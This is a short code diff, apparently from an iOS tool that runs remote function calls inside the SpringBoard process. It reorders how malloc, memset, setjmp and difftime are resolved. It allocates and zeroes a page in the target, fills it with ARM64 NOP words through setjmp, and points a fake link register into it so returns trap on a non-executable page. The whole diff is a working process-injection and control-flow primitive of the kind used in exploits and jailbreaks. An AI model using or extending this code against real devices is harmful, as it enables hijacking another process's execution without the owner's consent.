@@ -1973,26 +1973,30 @@ int rc_run_custom_session(RCSpringBoardSessionBlock setupBlock, NSError **error)
     // (objc_autoreleaseReturnValue callerAcceptsOptimizedReturn) can inspect
     // *(uint32_t *)LR without faulting on 0x401 while RET still traps at XN=1.
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
-    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
-    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    uint64_t memsetFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
     uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
     BOOL safeLRReady = NO;
-    if (mallocFn && setjmpFn && difftimeFn) {
+    if (mallocFn && memsetFn && setjmpFn && difftimeFn) {
         uint64_t mArg = 0x400;
         uint64_t safePage = rc_session_call(&s, mallocFn, &mArg, 1, 8000);
         if (s.havePending && !s.lastCallFaulted && safePage) {
+            rc_session_call(&s, memsetFn, (uint64_t[]){safePage, 0, 0x400}, 3, 8000);
             uint64_t nops[10];
             for (int ni = 0; ni < 10; ++ni) {
                 nops[ni] = 0xd503201fd503201fULL;
             }
-            rc_session_call_data(&s, setjmpFn, &safePage, 1, nops, 10, 8000);
             if (s.havePending && !s.lastCallFaulted) {
-                s.fakeLR = safePage + 0x10;
-                uint64_t dArgs[2] = {1, 0};
-                rc_session_call(&s, difftimeFn, dArgs, 2, 8000);
+                rc_session_call_data(&s, setjmpFn, &safePage, 1, nops, 10, 8000);
                 if (s.havePending && !s.lastCallFaulted) {
-                    safeLRReady = YES;
-                    NSLog(@"[rc] custom: armed RW non-exec safeLR=%#llx", s.fakeLR);
+                    s.fakeLR = safePage + 0x10;
+                    uint64_t dArgs[2] = {1, 0};
+                    rc_session_call(&s, difftimeFn, dArgs, 2, 8000);
+                    if (s.havePending && !s.lastCallFaulted) {
+                        safeLRReady = YES;
+                        NSLog(@"[rc] custom: armed RW non-exec safeLR=%#llx", s.fakeLR);
+                    }
                 }
             }
         }
